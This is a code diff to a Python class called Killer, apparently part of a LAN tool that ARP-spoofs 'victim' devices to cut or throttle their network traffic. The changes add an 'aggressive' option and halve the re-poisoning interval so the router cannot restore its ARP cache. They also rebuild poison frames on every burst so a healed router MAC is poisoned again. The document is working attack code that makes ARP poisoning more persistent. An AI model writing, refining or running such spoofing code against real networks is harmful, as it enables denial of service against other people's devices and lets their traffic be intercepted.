@@ -1074,7 +1074,7 @@ class Killer:
         if mac_address_is_usable(mac):
             victim['mac'] = mac
 
-    def kill(self, victim, wait_after=2, *, traffic_cut=True, ics_mode=False):
+    def kill(self, victim, wait_after=2, *, traffic_cut=True, ics_mode=False, aggressive=None):
         """
         Spoofing victim.
         Default 2 second delay - ARP cache lasts 30-120s, no need to spam.
@@ -1107,11 +1107,13 @@ class Killer:
         self._pin_local_gateway_neighbor_async()
         # Instant path first: poison + cut. Forwarding disable / probes come after.
         self._poison_arp_now(victim, seq, repeats=3, delay_s=0)
+        if aggressive is None:
+            aggressive = bool(traffic_cut and not ics_mode)
         self._kill_arp_worker(
             victim,
             wait_after,
             seq,
-            aggressive=bool(traffic_cut and not ics_mode),
+            aggressive=bool(aggressive),
         )
         if not ics_mode and traffic_cut:
             self._apply_traffic_cut_sync(victim)
@@ -1595,7 +1597,9 @@ class Killer:
         if mac not in self.killed:
             # First poison is still immediate inside kill(). The worker must not
             # keep spraying every 50ms or this PC's gateway ARP sticks on us.
-            self.kill(victim, wait_after=2.0, traffic_cut=False)
+            # Same steady poison as Lag (1s). 2s let the router win ARP back,
+            # so most UDP never arrived here and the queue looked empty.
+            self.kill(victim, wait_after=1.0, traffic_cut=False, aggressive=True)
         if mac not in self.killed:
             self._udp_trickle_by_mac.pop(mac, None)
             return False
@@ -2018,7 +2022,11 @@ class Killer:
 
     @threaded
     def _kill_arp_worker(self, victim, wait_after=2, seq=0, *, aggressive=False):
-        frames = self._poison_frames(victim)
+        # Snapshot the key. Later ARP refresh must not retarget this loop onto
+        # a MAC string that is not the one stored in killed.
+        mac = str(victim.get('mac') or '')
+        if not mac:
+            return
 
         # Front-load short-interval reasserts so a missed first poison still sticks.
         # Kill (traffic_cut) uses a denser warmup; Lag/PctCut keep the lighter cadence.
@@ -2029,15 +2037,17 @@ class Killer:
             warmup_remaining = 4
             warmup_gap = 0.08
         while (
-            victim['mac'] in self.killed
+            mac in self.killed
             and self.iface.name != 'NULL'
-            and self._op_seq.get(victim['mac']) == seq
+            and self._op_seq.get(mac) == seq
         ):
+            # Rebuild each burst so a healed router MAC is what the router hears.
+            frames = self._poison_frames(victim)
             for frame in frames:
                 if (
-                    victim['mac'] not in self.killed
+                    mac not in self.killed
                     or self.iface.name == 'NULL'
-                    or self._op_seq.get(victim['mac']) != seq
+                    or self._op_seq.get(mac) != seq
                 ):
                     return
                 self._send_packet(frame)
@@ -2059,9 +2069,9 @@ class Killer:
             step = 0.05
             while slept < total_wait:
                 if (
-                    victim['mac'] not in self.killed
+                    mac not in self.killed
                     or self.iface.name == 'NULL'
-                    or self._op_seq.get(victim['mac']) != seq
+                    or self._op_seq.get(mac) != seq
                 ):
                     break
                 sleep(step)
